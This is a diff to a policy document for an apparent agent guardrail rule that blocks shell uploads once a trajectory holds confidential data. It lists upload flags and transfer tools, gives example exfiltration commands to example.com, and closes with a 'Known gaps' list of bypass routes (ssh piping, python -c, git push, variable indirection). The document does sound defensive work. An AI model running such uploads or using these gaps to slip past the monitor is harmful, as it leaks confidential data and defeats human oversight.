@@ -1,22 +1,40 @@
 ---
 id: ifc-forbid-shell-upload-confidential
-title: "Shell upload confidential"
+title: "No shell uploads after confidential data has been seen"
 effect: forbid
 actions: [ShellCommand]
-draft: true
+severity: high
 ---
 
-# Shell upload confidential
+# No shell uploads after confidential data has been seen
 
 ## What it blocks
 
-Block outbound shell uploads once the trajectory carries confidential data
+At the `Confidential` label, shell commands that look like uploads: `curl` with a body or file
+flag (`-d`, `--data*`, `--json`, `-F`, `--form`, `-T`, `--upload-file`), `wget` with
+`--post-data`, `--post-file`, `--body-data` or `--body-file`, and programs whose whole job is
+moving bytes elsewhere: `scp`, `sftp`, `rsync`, `nc`, `ncat`, `netcat`, `socat`, `ftp`, `lftp`,
+`tftp`. So `curl -d payload=abc https://example.com/collect` and
+`rsync -a ./out/ user@example.com:/backup/` are denied.
+
+A plain `curl -sS https://example.com/api/status` (a read) is allowed, as is the same upload on a
+trajectory with a lower label.
 
 ## Why
 
-Curl/wget invoked with a request body, and inherently bulk-transfer clients.
+At this tier, blocking every network client would stop ordinary work such as reading a public
+API. Cedar cannot see direction of transfer, so the rule keys on the flags that make a command
+upload-shaped, and on clients that are bulk transfer by nature.
 
 ## How it decides
+
+The label is the trajectory's high-water mark (`resource.label == Confidential`), so the
+scenarios first run a read to set it, then the shell command. The tier above is
+the sibling rule `ifc-forbid-shell-egress-highly-confidential`; this one is exactly `Confidential`
+so each rule has one job (a scenario shows the egress rule deciding at the higher tier). If the
+parser succeeded, the check is against `context.parse.program_flags` entries such as
+`curl:-d` and against `context.parse.programs`. If parsing failed, a conservative text fallback
+(`*curl*`, `*wget*`, `*scp *`, `*rsync*` and so on) denies any network client.
 
 <Cedar/>
 
@@ -26,4 +44,11 @@ Curl/wget invoked with a request body, and inherently bulk-transfer clients.
 
 ## Known gaps
 
-TODO: list what this rule does not catch.
+- Depends on the classifier raising the label; the event that raises it is not itself blocked.
+- `ssh` is not on the Confidential list (only scp/sftp/rsync), so `ssh host 'cat > file' < data`
+  passes at this tier.
+- A `curl` that sends data without a listed flag, such as `-X POST` with a body piped on stdin via
+  a config file, or a combined short-flag cluster, was not tested here and may pass.
+- Script-based uploads (`python -c`, `node -e`), `git push`, `aws s3 cp`, `gh`, `docker push` and
+  similar are not matched.
+- Variable indirection can hide flags from the parser.
